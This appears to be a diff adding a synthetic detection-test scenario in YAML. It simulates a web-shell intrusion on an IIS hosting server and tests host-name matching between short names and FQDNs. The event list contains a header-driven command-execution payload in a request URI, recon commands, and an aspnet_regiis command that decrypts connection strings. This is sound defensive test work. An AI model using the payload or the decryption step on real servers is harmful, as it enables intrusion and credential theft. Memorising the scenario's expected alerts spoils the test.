@@ -1,0 +1,46 @@
+# Synthetic scenario (review 7 2026-12-13, finding 1). The inventory names the hosting server by its SHORT name only
+# (`stuweb104`, class B, Role hosting, no address); the server logs and reports its FQDN `stuweb104.example.org`. A lookup
+# that matches the observed name literally (the pre-pass-7 LogScale HOSTKEY) misses it and blocks; the observed value must
+# be normalised and tried as its short name too. Alerts High, no automated action anywhere.
+id: atk104_hosting_short_row_fqdn_event
+kind: attack
+title: 'Hosting server listed by its short name, events carry the FQDN - alerts High, no automated action'
+provenance:
+  - 'design decision 2026-12-13 (Role hosting = alert only); field source: a district AIA pilot (student web server, IIS + PHP + FTP uploads) - generalised, no case data'
+  - 'public: header-command web shell (X-Cmd) and aspnet_regiis -pdf connectionStrings tradecraft (as atk14 / atk61)'
+seed: 10404
+domain: corp.example.org
+assets:
+  - {host: stuweb104.example.org, ip: 192.0.2.204, class: untagged, role: iis, os: WindowsServer2019}
+inventory_rows:
+  - {host: stuweb104, ip: '', class: B, role: hosting}
+actors:
+  op: 203.0.113.204
+events:
+  # the operator drives a header-command shell (two command requests in 7 min = corroborated AIA-05 High, web)
+  - {t: 0, type: web_request, src: op, method: GET, uri: '/:”,1) #If P=0 End Sub Shared Sub New System.Diagnostics.Process.Start(“cmd.exe”, “/c ” + HttpContext.Current.Request.Headers(“X-Cmd”)) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx/', query: x, status: 500, ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0', headers: {X-Cmd: 'whoami /all'}, bytes: 3605}
+  - {dt: 0.2, type: process_create, image: cmd.exe, parent_image: w3wp.exe, user: 'IIS APPPOOL\DefaultAppPool', cmdline: 'cmd.exe /c whoami /all', step: VERIFY}
+  - {dt: 0.05, type: process_create, image: whoami.exe, parent_image: cmd.exe, user: 'IIS APPPOOL\DefaultAppPool', cmdline: 'whoami  /all'}
+  - {t: 420, type: web_request, src: op, method: GET, uri: '/:”,1) #If P=0 End Sub Shared Sub New System.Diagnostics.Process.Start(“cmd.exe”, “/c ” + HttpContext.Current.Request.Headers(“X-Cmd”)) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx/', query: x, status: 500, ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0', headers: {X-Cmd: 'ipconfig /all'}, bytes: 3605}
+  - {dt: 0.2, type: process_create, image: cmd.exe, parent_image: w3wp.exe, user: 'IIS APPPOOL\DefaultAppPool', cmdline: 'cmd.exe /c ipconfig /all', step: RECON}
+  - {dt: 0.05, type: process_create, image: ipconfig.exe, parent_image: cmd.exe, user: 'IIS APPPOOL\DefaultAppPool', cmdline: 'ipconfig  /all'}
+  # a script page written into the web root by the worker (WRITE): the third distinct step = AIA-SEQ High
+  - {t: 900, type: file_create, image: w3wp.exe, path: 'C:\inetpub\wwwroot\s_atk10.aspx', size: 2210, step: WRITE}
+  # KEY PROVEN: the aspnet_regiis.exe image under the worker decrypts connectionStrings (AIA-03 High alone)
+  - {t: 1500, type: process_create, image: cmd.exe, parent_image: w3wp.exe, user: 'IIS APPPOOL\DefaultAppPool', cmdline: 'cmd.exe /c C:\Windows\Microsoft.NET\Framework64\v4.0.30319\aspnet_regiis.exe -pdf "connectionStrings" C:\inetpub\wwwroot', step: KEY}
+  - {dt: 0.3, type: process_create, image: 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\aspnet_regiis.exe', parent_image: cmd.exe, user: 'IIS APPPOOL\DefaultAppPool', cmdline: 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\aspnet_regiis.exe -pdf "connectionStrings" C:\inetpub\wwwroot', step: KEY, key: proven}
+expected:
+  aia:
+    - {id: AIA-SEQ, confidence: High, via: [edr]}
+    - {id: AIA-03, confidence: High, via: [edr], strict: true}
+    - {id: AIA-05, confidence: High, via: [web]}
+  # Role hosting = alert only: every automated action is forbidden on every platform, in every mode (S17)
+  forbid_actions: [isolate, quarantine, kill, block-write, block, block-hold]
+  top_confidence: High
+  target_class: B
+  response:
+    A: 'auto: block IP (no expiry, human release), kill process, quarantine file; page now; isolation human-approved (<15 min)'
+    B: 'auto: block IP, kill process tree, quarantine file, recycle app pool; isolation one-click'
+    C: 'auto-isolate + block IP + collect investigation package'
+    D: 'auto-isolate + block IP'
+    E: 'auto-isolate'
